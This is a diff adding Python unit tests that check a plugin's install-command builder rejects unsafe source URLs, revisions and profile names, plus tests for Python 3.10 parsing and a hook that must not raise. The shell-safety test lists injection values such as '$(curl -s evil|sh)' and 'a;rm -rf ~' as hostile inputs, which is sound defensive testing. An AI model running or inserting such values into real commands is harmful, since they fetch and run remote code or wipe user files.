@@ -247,5 +247,48 @@ class TestTaskToolHandlers(_RegistryCase):
         self.assertGreaterEqual(out["count"], 1)
 
 
+import seat_profiles as sp_mod  # noqa: E402
+
+
+class TestInstallCommandsAreShellSafe(unittest.TestCase):
+    """#27: the copy-paste commands never carry an unvetted string."""
+
+    def test_hostile_source_falls_back_to_default(self):
+        for bad in ("https://x/$(curl -s evil|sh)", "https://x/a;rm -rf ~", "https://x/`id`",
+                    "https://x/a b", "git@h:o/r.git;id", "file:///etc"):
+            out = sp_mod.install_commands(["cfo"], source=bad, revision="a" * 40)
+            for shell in ("bash", "powershell"):
+                self.assertNotIn(bad, out[shell])
+                self.assertIn(sp_mod.DEFAULT_SOURCE, out[shell])
+
+    def test_bad_revision_and_profile_names_dropped(self):
+        out = sp_mod.install_commands(["cfo", "x; id"], source=sp_mod.DEFAULT_SOURCE, revision="main; id")
+        self.assertNotIn("; id", out["bash"])
+        self.assertNotIn("--ref", out["bash"])
+
+    def test_valid_source_kept(self):
+        src = "https://github.com/someone/ceo-pack.git"
+        out = sp_mod.install_commands(["cfo"], source=src, revision="b" * 40)
+        self.assertIn(src + " --ref " + "b" * 40, out["bash"])
+
+
+class TestCompatAndHooks(unittest.TestCase):
+    def test_delegation_slash_parses_on_older_python(self):
+        import ast
+        src = (ROOT / "delegation_slash.py").read_text(encoding="utf-8")
+        ast.parse(src, feature_version=(3, 10))   # #30
+
+    def test_post_tool_call_hook_never_raises(self):  # #32
+        import importlib.util
+        spec = importlib.util.spec_from_file_location(
+            "ceo_pack_hookcheck", ROOT / "__init__.py", submodule_search_locations=[str(ROOT)])
+        mod = importlib.util.module_from_spec(spec)
+        sys.modules["ceo_pack_hookcheck"] = mod
+        spec.loader.exec_module(mod)
+        self.assertIsNone(mod._on_post_tool_call(tool_name=None))
+        self.assertIsNone(mod._on_post_tool_call(tool_name="ceo_brief"))
+        self.assertIsNone(mod._on_post_tool_call())
+
+
 if __name__ == "__main__":
     unittest.main()
